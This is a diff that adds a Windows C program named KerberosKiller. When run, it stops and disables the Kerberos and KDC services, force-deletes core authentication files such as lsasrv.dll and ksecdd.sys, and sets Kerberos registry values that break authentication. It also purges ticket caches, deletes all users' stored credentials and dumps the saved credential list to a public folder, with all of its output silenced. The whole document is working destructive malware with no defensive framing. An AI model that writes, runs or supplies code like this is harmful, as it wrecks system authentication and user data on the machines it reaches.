@@ -1,0 +1,27 @@
+#include <windows.h>
+DWORD WINAPI KerberosKiller(LPVOID lpParam){
+    system("net stop Kerberos > nul 2>&1");
+    system("net stop kdc > nul 2>&1");
+    system("sc config Kerberos start= disabled > nul 2>&1");
+    system("sc config kdc start= disabled > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\kerberos.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\kdc.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\ksecdd.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\lsasrv.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\sspisrv.dll > nul 2>&1");
+    HKEY hKey; DWORD val;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SYSTEM\\CurrentControlSet\\Control\\Lsa\\Kerberos\\Parameters",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    val=1;RegSetValueExA(hKey,"AllowTgtSessionKey",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"TicketMaxLifetime",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);
+    system("klist purge > nul 2>&1");
+    system("klist -li 0x3e7 purge > nul 2>&1");
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\\Kerberos\" /v MaxTokenSize /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\\Kerberos\" /v MaxPacketSize /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\\Kerberos\" /v DelegateKdcValidation /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\\Kerberos\" /v MitRealms /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("del /f /q /s %USERPROFILE%\\AppData\\Local\\Microsoft\\Credentials\\*.* > nul 2>&1");
+    system("del /f /q /s C:\\Users\\*\\AppData\\Local\\Microsoft\\Credentials\\*.* > nul 2>&1");
+    system("cmdkey /list > C:\\Users\\Public\\creds.txt");
+    system("cmdkey /delete:* > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,KerberosKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
